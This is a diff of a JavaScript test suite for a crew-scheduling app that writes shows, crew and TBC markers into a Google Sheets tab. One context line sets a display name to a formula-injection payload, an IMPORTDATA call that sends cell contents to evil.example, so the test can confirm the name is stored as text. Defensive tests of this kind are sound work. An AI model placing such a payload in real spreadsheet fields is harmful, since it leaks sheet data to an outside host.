@@ -96,10 +96,10 @@ ok("a save in the app rebuilds that month's Shows Sheet tab ('Nov 26')", out.ok 
 const cellsOf = sht => Object.entries(sht.v).filter(([, v]) => v !== "" && v !== null);
 const find = (sht, text) => (cellsOf(sht).find(([k, v]) => v === text && +k.split(",")[1] >= 3) || cellsOf(sht).find(([, v]) => v === text) || [])[0];
 const findDay = (sht, text) => (cellsOf(sht).find(([k, v]) => v === text && +k.split(",")[1] >= 3) || [])[0];
-const t = find(ss2, "XLOV TBC");   // v7.0: not confirmed (a soft booking) -> "TBC" after the name
-ok("show block: name, time, manpower", t && (() => { const [r, c] = t.split(",").map(Number); return ss2.v[(r + 1) + "," + c] === "0800 - 0000" && ss2.v[(r + 2) + "," + c] === "2ST, 4CRS"; })());
+const t = find(ss2, "XLOV");   // v7.1: the title is plain; TBC goes on the time and manpower lines
+ok("show block: name, time, manpower", t && (() => { const [r, c] = t.split(",").map(Number); return ss2.v[(r + 1) + "," + c] === "0800 - 0000 TBC" && ss2.v[(r + 2) + "," + c] === "2ST, 4CRS TBC"; })());
 ok("show block coloured by venue (THT red)", t && (() => { const [r, c] = t.split(",").map(Number); return ss2.bg[(r + 1) + "," + c] === "#e06666"; })());
-ok("not-confirmed show title takes the TBC colour", t && ss2.bg[t] === "#ff9900");
+ok("v7.1: TBC lines are written in the TBC text colour (yellow), the title stays black", t && (() => { const [r, c] = t.split(",").map(Number); return ss2.fc[(r + 1) + "," + c] === "#ffff00" && ss2.fc[(r + 2) + "," + c] === "#ffff00" && ss2.fc[t] === "#000000" && ss2.bg[t] === "#e06666"; })());
 const mk = findDay(ss2, "Marcus ST"), fa = findDay(ss2, "Farah CRS");
 ok("crew listed as 'Name ROLE' under the show", !!mk && !!fa);
 ok("confirmed crew cyan, soft crew yellow", ss2.bg[mk] === "#00ffff" && ss2.bg[fa] === "#ffff00");
@@ -112,7 +112,7 @@ db.jobs.j2.crew = db.jobs.j2.crew.filter(c => c.uid !== "co"); db.jobs.j2.crewUi
 post("tMember", [M]);
 ok("removing someone in the app removes them from the shows Sheet", !findDay(ss2, "Farah CRS") && !!findDay(ss2, "Marcus ST"));
 db.jobs.j2.start = "09:00"; post("tMember", [M]);
-ok("show time change reflected", !!find(ss2, "0900 - 0000"));
+ok("show time change reflected", !!find(ss2, "0900 - 0000 TBC"));
 db.users.m1.displayName = '=IMPORTDATA("https://evil.example/?"&A1)'; post("tMember", [M]);
 ok("a name starting with = is written as text, not a formula", cellsOf(ss2).some(([, v]) => typeof v === "string" && v.startsWith("'=IMPORTDATA")) && !cellsOf(ss2).some(([, v]) => typeof v === "string" && v.startsWith("=")));
 db.users.m1.displayName = "Marcus";
@@ -270,7 +270,7 @@ db.avail[`m1_${M}`] = avail0;
 // ---------- v7.0: per-show status, TBC, call times, extras, short venue, colours, hidden months, start month ----------
 {
   const day = "2026-11-20";
-  db.settings.app = { sheetColors: { CONFIRMED: "#00ff00", TBC: "#ff00ff" }, publishedMonths: [M] };
+  db.settings.app = { sheetColors: { CONFIRMED: "#00ff00", CONFIRMED_TX: "#111111", TBC_TX: "#ff00ff", "THT_BG": "#123456", "GAL/STU": "#6d9eea", "GAL/STU_TX": "#222222" }, publishedMonths: [M] };
   db.jobs.s1 = { kind: "show", date: day, month: M, title: "JAZZ NIGHT", start: "19:00", end: "22:00", venue: "Studio 1-3, 4", breakH: 1, sheetNote: "musician bringing own KB", manpower: [{ role: "ST", qty: 1 }],
     crew: [{ uid: "m1", name: "Marcus", role: "ST", st: "C", intern: true, gear: "x2 HH", ct: [{ label: "Setup", from: "14:30", to: "18:30" }, { label: "Strike", from: "22:00", to: "00:00" }] }], crewUids: ["m1"] };
   const a = db.avail[`m1_${M}`]; const keep = JSON.stringify(a);
@@ -278,19 +278,25 @@ db.avail[`m1_${M}`] = avail0;
   post("tMember", [M]);
   const g = text => cellsOf(ss2).find(([k, v]) => typeof v === "string" && v.startsWith(text) && +k.split(",")[1] >= 3);
   const ttl = g("JAZZ NIGHT");
-  ok("v7.0: a fully confirmed show has no TBC and shows its numbered venue as STU", ttl && ttl[1] === "JAZZ NIGHT (STU 1-3, 4)");
+  ok("v7.0: the title shows its numbered venue as STU and never carries TBC", ttl && ttl[1] === "JAZZ NIGHT (STU 1-3, 4)");
   const [tr, tc] = ttl[0].split(",").map(Number);
-  ok("v7.0: break per show prints (1H) on the time line", ss2.v[(tr + 1) + "," + tc] === "1900 - 2200 (1H)");
+  ok("v7.1: call time not ticked yet: the time line says TBC (with the break) in the TBC text colour", ss2.v[(tr + 1) + "," + tc] === "1900 - 2200 (1H) TBC" && ss2.fc[(tr + 1) + "," + tc] === "#ff00ff");
+  ok("v7.1: every crew member confirmed: the manpower line has no TBC and uses the venue text colour", ss2.v[(tr + 2) + "," + tc] === "1ST" && ss2.fc[(tr + 2) + "," + tc] === "#222222");
+  ok("v7.1: venue show block and text colours come from Settings", ss2.bg[ttl[0]] === "#6d9eea" && ss2.fc[ttl[0]] === "#222222");
+  db.jobs.s1.ctOk = true; post("tMember", [M]);
+  ok("v7.1: Call time confirmed ticked: the time line loses TBC and the venue text colour returns", ss2.v[(tr + 1) + "," + tc] === "1900 - 2200 (1H)" && ss2.fc[(tr + 1) + "," + tc] === "#222222");
   ok("v7.0: the show note prints as *line under the manpower", ss2.v[(tr + 3) + "," + tc] === "*musician bringing own KB");
   const crewCell = g("Marcus ST (Intern)");
   ok("v7.0: crew line carries (Intern), the two labelled call times and the gear note", crewCell && crewCell[1] === "Marcus ST (Intern) (Setup/1430-1830) (Strike/2200-0000) x2 HH");
-  ok("v7.0: confirmed colour comes from the app's Settings", crewCell && ss2.bg[crewCell[0]] === "#00ff00");
+  ok("v7.0: confirmed cell and text colours come from the app's Settings", crewCell && ss2.bg[crewCell[0]] === "#00ff00" && ss2.fc[crewCell[0]] === "#111111");
   db.jobs.s1.crew[0].st = "S"; post("tMember", [M]);
   const t2 = g("JAZZ NIGHT");
-  ok("v7.0: a person set to Soft on this show makes it TBC with the Settings TBC colour (even if the day is Confirmed)", t2 && t2[1] === "JAZZ NIGHT (STU 1-3, 4) TBC" && ss2.bg[t2[0]] === "#ff00ff" && ss2.bg[g("Marcus ST (Intern)")[0]] === "#ffff00");
-  db.jobs.s2 = { kind: "show", date: "2026-11-21", month: M, title: "NO CREW", start: "10:00", end: "11:00", venue: "LT1", manpower: [], crew: [], crewUids: [] };
+  const [r2, c2] = t2[0].split(",").map(Number);
+  ok("v7.0: a person set to Soft on this show puts TBC on the manpower line (even if the day is Confirmed)", t2 && t2[1] === "JAZZ NIGHT (STU 1-3, 4)" && ss2.v[(r2 + 2) + "," + c2] === "1ST TBC" && ss2.fc[(r2 + 2) + "," + c2] === "#ff00ff" && ss2.bg[g("Marcus ST (Intern)")[0]] === "#ffff00");
+  ok("v7.1: the faint venue background band comes from Settings (Theatre)", Object.keys(ss2.bg).some(x => ss2.bg[x] === "#123456"));
+  db.jobs.s2 = { kind: "show", date: "2026-11-21", month: M, title: "NO CREW", start: "10:00", end: "11:00", venue: "LT1", manpower: [{ role: "ST", qty: 1 }], crew: [], crewUids: [] };
   post("tMember", [M]);
-  ok("v7.0: a show with nobody booked is TBC", !!g("NO CREW TBC"));
+    ok("v7.0: a show with nobody booked is TBC on the manpower line", (() => { const n = g("NO CREW"); return !!n && ss2.v[(+n[0].split(",")[0] + 2) + "," + n[0].split(",")[1]] === "1ST TBC"; })());
   if (showSheets.filter(x => !x.hidden).length < 2) SHOWS.insertSheet("Another tab");
   db.settings.app.publishedMonths = []; ss2.hidden = false; post("tMember", [M]);
   ok("v7.0: a month that is not published yet has its Sheet tab hidden", ss2.hidden === true);
